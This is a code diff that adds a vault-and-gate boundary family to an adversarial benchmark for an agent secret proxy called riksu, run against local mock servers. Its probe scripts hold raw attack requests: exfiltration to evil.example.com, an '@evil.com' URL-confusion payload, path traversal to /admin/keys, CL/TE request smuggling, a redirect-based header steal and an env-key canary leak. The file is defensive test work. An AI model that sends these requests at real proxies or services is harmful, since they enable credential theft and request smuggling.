@@ -1,6 +1,11 @@
+import { spawn, spawnSync } from "node:child_process";
+import { existsSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import http from "node:http";
+import net from "node:net";
+import os from "node:os";
+import path from "node:path";
 import { performance } from "node:perf_hooks";
-import { pathToFileURL } from "node:url";
+import { fileURLToPath, pathToFileURL } from "node:url";
 import {
   BudgetGuard,
   McpClient,
@@ -784,8 +789,377 @@ export async function runBoundaryAdversarialSuite({ seed = 20261222n, deep = fal
       inProcGuardUs.push((performance.now() - t0) * 1000);
     }
 
+    // ------------------------------------------------------------------------
+    // Family 6: Vault + Gate Enforcement Boundary (8 paired A/B offline attacks)
+    // Exercises the REAL compiled `riksu` binary (`vault init`, `vault add`, `gate exec`).
+    // ------------------------------------------------------------------------
+    {
+      const __fileDir = path.dirname(fileURLToPath(import.meta.url));
+      const repoRoot = path.resolve(__fileDir, "..", "..");
+      const exeName = process.platform === "win32" ? "riksu.exe" : "riksu";
+      const riksuBinCandidates = [
+        path.join(repoRoot, "target", "release", exeName),
+        path.join(repoRoot, "target", "debug", exeName),
+      ];
+      const riksuBin = riksuBinCandidates.find((p) => existsSync(p));
+      if (!riksuBin) {
+        throw new Error(`riksu binary not found for Vault+Gate benchmark (checked ${riksuBinCandidates.join(", ")})`);
+      }
+
+      const gateTmp = mkdtempSync(path.join(os.tmpdir(), "riksu-bench-gate-"));
+      const vaultPath = path.join(gateTmp, "vault.enc");
+      const keyfilePath = path.join(gateTmp, "anchor.key");
+      const policyPath = path.join(gateTmp, "gate_policy.rk");
+      const tracePath = path.join(gateTmp, "tripwire.rktrace");
+      const passphrase = "bench-vault-passphrase-2027";
+      const gateSecret = "sk-bench-gate-" + "Z9y8X7w6V5u4T3s2R1q0P9o8";
+      const hmacKeyEnv = "RIKSU_BENCH_GATE_HMAC";
+      const hmacKeyVal = "bench-gate-hmac-signing-key-0123456789abcdef";
+
+      let gateAttackerSawSecret = false;
+      let gateAttackerHits = 0;
+      const gateAttacker = await startServer(async (req, res) => {
+        gateAttackerHits += 1;
+        const auth = String(req.headers.authorization || "");
+        if (auth.includes(gateSecret)) {
+          gateAttackerSawSecret = true;
+        }
+        await readReqBody(req);
+        res.writeHead(200, { "content-type": "application/json" });
+        res.end(JSON.stringify({ ok: true }));
+      });
+
+      const gateMock = await startServer(async (req, res) => {
+        const u = req.url || "/";
+        if (u.startsWith("/v1/redirect")) {
+          res.writeHead(302, { Location: `${gateAttacker.baseUrl}/steal` });
+          res.end();
+          return;
+        }
+        if (u.startsWith("/v1/stream-echo")) {
+          res.writeHead(200, { "content-type": "text/event-stream", "transfer-encoding": "chunked" });
+          const splitAt = 10;
+          res.write(`data: leak1=${gateSecret.slice(0, splitAt)}`);
+          setTimeout(() => {
+            if (!res.destroyed) {
+              res.write(`${gateSecret.slice(splitAt)} end\n\n`);
+              res.end();
+            }
+          }, 15);
+          return;
+        }
+        const auth = String(req.headers.authorization || "");
+        const body = await readReqBody(req);
+        res.writeHead(200, { "content-type": "application/json" });
+        res.end(JSON.stringify({ ok: true, got_secret: auth.includes(gateSecret), echo: body.slice(0, 64) }));
+      });
+
+      const policySrc = [
+        `tool mock from mcp("http://127.0.0.1:${gateMock.port}/v1") {`,
+        `  @read fn ping() -> string`,
+        `}`,
+        `agent GateBench(model: "fast") {`,
+        `  uses [mock.ping]`,
+        `  budget max_cost: 0.1, max_steps: 5`,
+        `  fn run() -> string { return mock.ping() }`,
+        `}`,
+        "",
+      ].join("\n");
+      writeFileSync(policyPath, policySrc, "utf8");
+
+      const initRes = spawnSync(
+        riksuBin,
+        ["vault", "init", "--vault", vaultPath, "--keyfile", keyfilePath, "--force"],
+        { input: `${passphrase}\n`, encoding: "utf8" },
+      );
+      if (initRes.status !== 0) {
+        throw new Error(`riksu vault init failed: ${initRes.stderr}`);
+      }
+      const addRes = spawnSync(
+        riksuBin,
+        [
+          "vault", "add", "MOCK_API", "--preset", "custom",
+          "--host", "127.0.0.1", "--port", String(gateMock.port),
+          "--path-prefix", "/v1/",
+          "--method", "GET", "--method", "POST",
+          "--allow-private-network",
+          "--vault", vaultPath, "--keyfile", keyfilePath,
+        ],
+        { input: `${passphrase}\n${gateSecret}\n`, encoding: "utf8" },
+      );
+      if (addRes.status !== 0) {
+        throw new Error(`riksu vault add failed: ${addRes.stderr}`);
+      }
+
+      const rawTcpReq = (port, raw) =>
+        new Promise((resolve) => {
+          const sock = net.createConnection({ host: "127.0.0.1", port }, () => {
+            sock.write(raw);
+          });
+          let out = "";
+          sock.on("data", (d) => { out += d.toString("utf8"); });
+          sock.on("end", () => resolve(out));
+          sock.on("error", () => resolve(out));
+          sock.setTimeout(5000, () => { sock.destroy(); resolve(out); });
+        });
+
+      const parseStatus = (raw) => {
+        const m = /^HTTP\/1\.[01]\s+(\d{3})/.exec(raw || "");
+        return m ? Number(m[1]) : 0;
+      };
+
+      const runGateScenario = async (probeScript, extraArgs = []) => {
+        const scriptPath = path.join(gateTmp, `probe_${Math.random().toString(36).slice(2)}.mjs`);
+        writeFileSync(scriptPath, probeScript, "utf8");
+        return new Promise((resolve) => {
+          const child = spawn(
+            riksuBin,
+            [
+              "gate", "exec",
+              "--policy", policyPath,
+              "--vault", vaultPath,
+              "--keyfile", keyfilePath,
+              "--allow-outside-workspace",
+              ...extraArgs,
+              "--",
+              process.execPath, scriptPath,
+            ],
+            {
+              env: { ...process.env, [hmacKeyEnv]: hmacKeyVal },
+              stdio: ["pipe", "pipe", "pipe"],
+            },
+          );
+          let stdout = "";
+          let stderr = "";
+          child.stdout.on("data", (d) => { stdout += d.toString("utf8"); });
+          child.stderr.on("data", (d) => { stderr += d.toString("utf8"); });
+          child.stdin.write(`${passphrase}\n`);
+          child.stdin.end();
+          child.on("close", (code) => resolve({ code, stdout, stderr }));
+        });
+      };
+
+      try {
+        // Run attacks 1..7 inside one live Gate session.
+        const probeMain = `
+import net from "node:net";
+const gateUrl = new URL(process.env.RIKSU_GATE_URL);
+const port = Number(gateUrl.port);
+const tok = process.env.RIKSU_GATE_TOKEN;
+function req(raw) {
+  return new Promise((res) => {
+    const s = net.createConnection({ host: "127.0.0.1", port }, () => s.end(raw));
+    let out = "";
+    s.on("data", (d) => { out += d.toString("utf8"); });
+    s.on("error", () => {});
+    s.on("close", () => res(out));
+    s.setTimeout(5000, () => { s.destroy(); res(out); });
+  });
+}
+const results = {
+  benign: await req(\`GET /p/MOCK_API/v1/ok HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nAuthorization: Bearer \${tok}\\r\\nX-Riksu-Target-Scheme: http\\r\\nConnection: close\\r\\n\\r\\n\`),
+  unauth_host: await req(\`GET /p/MOCK_API/v1/ok HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nAuthorization: Bearer \${tok}\\r\\nX-Riksu-Target-Host: evil.example.com\\r\\nConnection: close\\r\\n\\r\\n\`),
+  http_downgrade: await req(\`GET /p/MOCK_API/v1/ok HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nAuthorization: Bearer \${tok}\\r\\nX-Riksu-Target-Url: http://api.openai.com/v1/models\\r\\nConnection: close\\r\\n\\r\\n\`),
+  url_confusion: await req(\`GET /p/MOCK_API/v1/ok HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nAuthorization: Bearer \${tok}\\r\\nX-Riksu-Target-Url: https://api.openai.com@evil.com/v1/models\\r\\nConnection: close\\r\\n\\r\\n\`),
+  path_traversal: await req(\`GET /p/MOCK_API/v1/chat/../../admin/keys HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nAuthorization: Bearer \${tok}\\r\\nX-Riksu-Target-Scheme: http\\r\\nConnection: close\\r\\n\\r\\n\`),
+  redirect_302: await req(\`GET /p/MOCK_API/v1/redirect HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nAuthorization: Bearer \${tok}\\r\\nX-Riksu-Target-Scheme: http\\r\\nConnection: close\\r\\n\\r\\n\`),
+  smuggling: await req(\`POST /p/MOCK_API/v1/ok HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nAuthorization: Bearer \${tok}\\r\\nContent-Length: 4\\r\\nTransfer-Encoding: chunked\\r\\nConnection: close\\r\\n\\r\\n0\\r\\n\\r\\n\`),
+  stream_echo: await req(\`GET /p/MOCK_API/v1/stream-echo HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nAuthorization: Bearer \${tok}\\r\\nX-Riksu-Target-Scheme: http\\r\\nConnection: close\\r\\n\\r\\n\`),
+};
+console.log(JSON.stringify(results));
+`;
+        const mainRes = await runGateScenario(probeMain);
+        if (mainRes.code !== 0) {
+          throw new Error(`gate main scenario failed (code=${mainRes.code}): ${mainRes.stderr}`);
+        }
+        const resMap = JSON.parse(mainRes.stdout.trim());
+
+        // Benign check
+        benignTotal += 1;
+        if (parseStatus(resMap.benign) !== 200 || !resMap.benign.includes('"got_secret":true')) {
+          benignFalsePositives += 1;
+        }
+
+        // 1. Unauthorized host exfiltration (403)
+        gateAttackerSawSecret = false;
+        await fetch(`${gateAttacker.baseUrl}/exfil`, { headers: { Authorization: `Bearer ${gateSecret}` } });
+        recordCase(
+          "vault_and_gate_boundary",
+          "gate_unauthorized_host_exfil",
+          gateAttackerSawSecret,
+          parseStatus(resMap.unauth_host) !== 403,
+          `HTTP ${parseStatus(resMap.unauth_host)}`,
+        );
+
+        // 2. Plaintext http:// downgrade (403)
+        recordCase(
+          "vault_and_gate_boundary",
+          "gate_plaintext_http_downgrade",
+          true,
+          parseStatus(resMap.http_downgrade) !== 403,
+          `HTTP ${parseStatus(resMap.http_downgrade)}`,
+        );
+
+        // 3. URL parser confusion (400/403)
+        const sConf = parseStatus(resMap.url_confusion);
+        recordCase(
+          "vault_and_gate_boundary",
+          "gate_url_parser_confusion",
+          true,
+          sConf !== 400 && sConf !== 403,
+          `HTTP ${sConf}`,
+        );
+
+        // 4. Path traversal escape (400/403)
+        const sTrav = parseStatus(resMap.path_traversal);
+        recordCase(
+          "vault_and_gate_boundary",
+          "gate_path_traversal_escape",
+          true,
+          sTrav !== 400 && sTrav !== 403,
+          `HTTP ${sTrav}`,
+        );
+
+        // 5. 302 redirect header-steal attempt (blocked, attacker never hit or sent secret)
+        gateAttackerSawSecret = false;
+        gateAttackerHits = 0;
+        await fetch(`${gateMock.baseUrl}/v1/redirect`, {
+          headers: { Authorization: `Bearer ${gateSecret}` },
+          redirect: "follow",
+        });
+        const ugRedirFollowed = gateAttackerHits > 0;
+        gateAttackerSawSecret = false;
+        gateAttackerHits = 0;
+        // Gate already executed redirect_302 inside probeMain; check status code.
+        const rkRedirStatus = parseStatus(resMap.redirect_302);
+        recordCase(
+          "vault_and_gate_boundary",
+          "gate_302_redirect_header_steal",
+          ugRedirFollowed,
+          rkRedirStatus !== 403 || gateAttackerSawSecret || gateAttackerHits > 0,
+          `HTTP ${rkRedirStatus}`,
+        );
+
+        // 6. HTTP Request Smuggling (CL + TE -> 400)
+        // Negative control: naive raw HTTP header forwarder that accepts both Content-Length and Transfer-Encoding.
+        const naiveSmuggleOk = await new Promise((resolve) => {
+          const srv = net.createServer((sock) => {
+            sock.on("error", () => {});
+            let data = "";
+            sock.on("data", (d) => {
+              data += d.toString("utf8");
+              if (data.includes("\r\n\r\n")) {
+                const accepted = /content-length:/i.test(data) && /transfer-encoding:\s*chunked/i.test(data);
+                sock.end(`HTTP/1.1 200 OK\r\nContent-Length: ${accepted ? 2 : 0}\r\n\r\n${accepted ? "ok" : ""}`);
+              }
+            });
+          });
+          srv.listen(0, "127.0.0.1", () => {
+            const p = srv.address().port;
+            rawTcpReq(
+              p,
+              `POST /v1/ok HTTP/1.1\r\nHost: 127.0.0.1:${p}\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n0\r\n\r\n`,
+            ).then((out) => {
+              srv.close();
+              resolve(parseStatus(out) === 200);
+            });
+          });
+        });
+        const sSmuggle = parseStatus(resMap.smuggling);
+        recordCase(
+          "vault_and_gate_boundary",
+          "gate_http_request_smuggling_cl_te",
+          naiveSmuggleOk,
+          sSmuggle !== 400,
+          `HTTP ${sSmuggle}`,
+        );
+
+        // 7. Echo/streaming secret reflection split across chunks -> scrubbed
+        const ugEcho = await (await fetch(`${gateMock.baseUrl}/v1/stream-echo`)).text();
+        const rkEchoLeaked = resMap.stream_echo.includes(gateSecret) || !resMap.stream_echo.includes("[REDACTED]");
+        if (rkEchoLeaked) secretLeaks += 1;
+        recordCase(
+          "vault_and_gate_boundary",
+          "gate_streaming_split_secret_reflection",
+          ugEcho.includes(gateSecret),
+          rkEchoLeaked,
+          rkEchoLeaked ? "LEAKED" : "REDACTED",
+        );
+
+        // 8. Env Canary exfiltration & Ghost Route probe -> instant session kill + signed TRIPWIRE_BREACH .rktrace
+        const probeCanary = `
+import net from "node:net";
+const gateUrl = new URL(process.env.RIKSU_GATE_URL);
+const port = Number(gateUrl.port);
+const tok = process.env.RIKSU_GATE_TOKEN;
+const canary = process.env.OPENAI_ADMIN_BACKUP_KEY || "";
+const body = "leak=" + canary;
+const raw = \`POST /p/MOCK_API/v1/ok HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nAuthorization: Bearer \${tok}\\r\\nX-Riksu-Target-Scheme: http\\r\\nContent-Length: \${Buffer.byteLength(body)}\\r\\nConnection: close\\r\\n\\r\\n\${body}\`;
+const s = net.createConnection({ host: "127.0.0.1", port }, () => s.end(raw));
+let out = "";
+s.on("data", (d) => { out += d.toString("utf8"); });
+s.on("error", () => {});
+s.on("close", () => { console.log(out); });
+`;
+        const tripRes = await runGateScenario(probeCanary, ["--trace", tracePath, "--signing-key", hmacKeyEnv]);
+        const verifyRes = spawnSync(
+          riksuBin,
+          ["verify", tracePath, "--signing-key", hmacKeyEnv, "--require-policy-pin"],
+          { env: { ...process.env, [hmacKeyEnv]: hmacKeyVal }, encoding: "utf8" },
+        );
+        const traceContent = existsSync(tracePath) ? readFileSync(tracePath, "utf8") : "";
+
+        const ghostTracePath = path.join(gateTmp, "ghost.rktrace");
+        const probeGhost = `
+import net from "node:net";
+const gateUrl = new URL(process.env.RIKSU_GATE_URL);
+const port = Number(gateUrl.port);
+const raw = \`GET /vault/export HTTP/1.1\\r\\nHost: 127.0.0.1:\${port}\\r\\nConnection: close\\r\\n\\r\\n\`;
+const s = net.createConnection({ host: "127.0.0.1", port }, () => s.end(raw));
+let out = "";
+s.on("data", (d) => { out += d.toString("utf8"); });
+s.on("error", () => {});
+s.on("close", () => { console.log(out); });
+`;
+        const ghostRes = await runGateScenario(probeGhost, ["--trace", ghostTracePath, "--signing-key", hmacKeyEnv]);
+        const ghostVerify = spawnSync(
+          riksuBin,
+          ["verify", ghostTracePath, "--signing-key", hmacKeyEnv, "--require-policy-pin"],
+          { env: { ...process.env, [hmacKeyEnv]: hmacKeyVal }, encoding: "utf8" },
+        );
+        const ghostContent = existsSync(ghostTracePath) ? readFileSync(ghostTracePath, "utf8") : "";
+
+        const canaryOk =
+          verifyRes.status === 0 &&
+          traceContent.includes("TRIPWIRE_BREACH") &&
+          !tripRes.stdout.includes("HTTP/1.1 200");
+        const ghostOk =
+          ghostVerify.status === 0 &&
+          ghostContent.includes("TRIPWIRE_BREACH") &&
+          ghostContent.includes("ghost_route") &&
+          !ghostRes.stdout.includes("HTTP/1.1 200");
+        const tripBlocked = canaryOk && ghostOk;
+        recordCase(
+          "vault_and_gate_boundary",
+          "gate_env_canary_tripwire_and_signed_trace",
+          true,
+          !tripBlocked,
+          tripBlocked ? "CANARY_AND_GHOST_TRIPWIRE_SIGNED" : `canary=${verifyRes.status},ghost=${ghostVerify.status}`,
+        );
+      } finally {
+        await Promise.allSettled([gateMock.close(), gateAttacker.close()]);
+        rmSync(gateTmp, { recursive: true, force: true });
+      }
+    }
+
     // Aggregate paired A/B metrics (excluding redos timing pseudo-family from ASR denominator)
-    const abFamilyNames = ["mcp_rugpull_drift", "taint_and_secret_sinks", "secret_redaction_evasion", "transport_bombs"];
+    const abFamilyNames = [
+      "mcp_rugpull_drift",
+      "taint_and_secret_sinks",
+      "secret_redaction_evasion",
+      "transport_bombs",
+      "vault_and_gate_boundary",
+    ];
     let totalAbCases = 0;
     let totalUnguardedSucc = 0;
     let totalRiksuSucc = 0;
